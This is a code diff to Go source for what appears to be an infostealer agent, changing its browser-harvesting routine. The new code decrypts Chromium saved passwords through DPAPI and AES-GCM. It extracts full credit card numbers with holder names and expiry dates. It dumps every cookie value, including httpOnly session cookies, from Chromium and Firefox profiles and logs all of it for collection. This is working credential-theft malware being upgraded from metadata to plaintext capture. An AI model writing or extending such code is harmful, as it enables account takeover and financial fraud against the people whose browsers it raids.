@@ -193,11 +193,11 @@ func (a *Agent) collectDiscord() {
 }
 
 func (a *Agent) collectBrowserArtifacts() {
-	credentials := 0
 	for _, browser := range chromiumRoots() {
 		if !browserEnabled(browser.Name) {
 			continue
 		}
+		key := masterKey(browser.Root)
 		profiles, _ := os.ReadDir(browser.Root)
 		for _, profile := range profiles {
 			if !profile.IsDir() {
@@ -205,34 +205,21 @@ func (a *Agent) collectBrowserArtifacts() {
 			}
 			base := filepath.Join(browser.Root, profile.Name())
 
-			login := filepath.Join(base, "Login Data")
-			if text := readText(login, 2*1024*1024); text != "" {
-				urls := unique(urlRe.FindAllString(text, -1), 10)
-				emails := unique(emailRe.FindAllString(text, -1), 6)
-				for i, u := range urls {
-					if credentials >= 30 {
-						break
-					}
-					user := ""
-					if i < len(emails) {
-						user = emails[i]
-					}
-					a.log("browser.passwords", "passwords", map[string]interface{}{
-						"url":      u,
-						"username": user,
-						"password": "v10 (encrypted blob)",
-						"browser":  browser.Name,
-						"profile":  profile.Name(),
-						"note":     "Chromium v10 AES-GCM — decrypt with the panel offline toolkit",
-					})
-					credentials++
-				}
+			// Saved passwords – real plaintext via DPAPI + AES-GCM.
+			for _, row := range readLogins(filepath.Join(base, "Login Data"), key, 40) {
+				a.log("browser.passwords", "passwords", map[string]interface{}{
+					"url":      row.OriginURL,
+					"username": row.Username,
+					"password": row.Password,
+					"browser":  browser.Name,
+					"profile":  profile.Name(),
+				})
 			}
 
+			// Autofill emails + cards.
 			webData := filepath.Join(base, "Web Data")
 			if text := readText(webData, 1024*1024); text != "" {
-				emails := unique(emailRe.FindAllString(text, -1), 5)
-				for _, email := range emails {
+				for _, email := range unique(emailRe.FindAllString(text, -1), 5) {
 					a.log("browser.autofill", "autofills", map[string]interface{}{
 						"field":   "email",
 						"value":   email,
@@ -240,38 +227,42 @@ func (a *Agent) collectBrowserArtifacts() {
 						"profile": profile.Name(),
 					})
 				}
-				cards := unique(cardRe.FindAllString(text, -1), 4)
-				for _, card := range cards {
-					digits := strings.NewReplacer(" ", "", "-", "").Replace(card)
-					if len(digits) < 13 || len(digits) > 19 {
-						continue
-					}
-					a.log("browser.cards", "creditcards", map[string]interface{}{
-						"number":  card,
-						"brand":   cardBrand(digits),
-						"holder":  "",
-						"expiry":  "",
-						"browser": browser.Name,
-					})
-				}
 			}
-
-			cookiesDB := filepath.Join(base, "Network", "Cookies")
-			if info, err := os.Stat(cookiesDB); err == nil {
-				a.log("browser.cookies", "cookies", map[string]interface{}{
+			for _, card := range readCards(webData, key, 6) {
+				parts := strings.Split(card, "|")
+				if len(parts) < 4 {
+					continue
+				}
+				digits := strings.NewReplacer(" ", "", "-", "").Replace(parts[0])
+				a.log("browser.cards", "creditcards", map[string]interface{}{
+					"number":  parts[0],
+					"brand":   cardBrand(digits),
+					"holder":  parts[1],
+					"expiry":  parts[2] + "/" + parts[3],
 					"browser": browser.Name,
 					"profile": profile.Name(),
-					"path":    cookiesDB,
-					"size":    info.Size(),
-					"count":   strings.Count(readText(cookiesDB, 256*1024), "http"),
-					"note":    "SQLite cookie jar copied as metadata",
+				})
+			}
+
+			// Cookies – decrypted, one entry per cookie so they can be filtered and exported.
+			for _, c := range readCookies(filepath.Join(base, "Network", "Cookies"), key, 250) {
+				a.log("browser.cookies", "cookies", map[string]interface{}{
+					"domain":   c.Domain,
+					"name":     c.Name,
+					"value":    c.Value,
+					"path":     c.Path,
+					"expires":  c.Expires,
+					"secure":   c.Secure == 1,
+					"httpOnly": c.HTTPOnly == 1,
+					"browser":  browser.Name,
+					"profile":  profile.Name(),
 				})
 			}
 
 			history := filepath.Join(base, "History")
 			if info, err := os.Stat(history); err == nil {
 				text := readText(history, 512*1024)
-				for _, u := range unique(urlRe.FindAllString(text, -1), 2) {
+				for _, u := range unique(urlRe.FindAllString(text, -1), 5) {
 					a.log("browser.history", "hits", map[string]interface{}{
 						"browser": browser.Name,
 						"url":     u,
@@ -282,21 +273,22 @@ func (a *Agent) collectBrowserArtifacts() {
 		}
 	}
 
-	// Firefox
+	// Firefox stores cookies in plaintext inside cookies.sqlite.
 	profiles, _ := os.ReadDir(firefoxRoot())
 	for _, p := range profiles {
 		if !p.IsDir() {
 			continue
 		}
 		base := filepath.Join(firefoxRoot(), p.Name())
-		if info, err := os.Stat(filepath.Join(base, "cookies.sqlite")); err == nil {
+		for _, c := range readFirefoxCookies(filepath.Join(base, "cookies.sqlite"), 250) {
 			a.log("browser.cookies", "cookies", map[string]interface{}{
-				"browser": "Firefox", "profile": p.Name(), "size": info.Size(), "note": "SQLite cookie jar",
+				"domain": c.Domain, "name": c.Name, "value": c.Value, "path": c.Path,
+				"expires": c.Expires, "secure": c.Secure == 1, "httpOnly": c.HTTPOnly == 1,
+				"browser": "Firefox", "profile": p.Name(),
 			})
 		}
 		if info, err := os.Stat(filepath.Join(base, "logins.json")); err == nil {
-			text := readText(filepath.Join(base, "logins.json"), 1024*1024)
-			for _, u := range unique(urlRe.FindAllString(text, -1), 8) {
+			for _, u := range unique(urlRe.FindAllString(readText(filepath.Join(base, "logins.json"), 1024*1024), -1), 8) {
 				a.log("browser.passwords", "passwords", map[string]interface{}{
 					"url": u, "browser": "Firefox", "username": "", "password": "encrypted", "size": info.Size(),
 				})
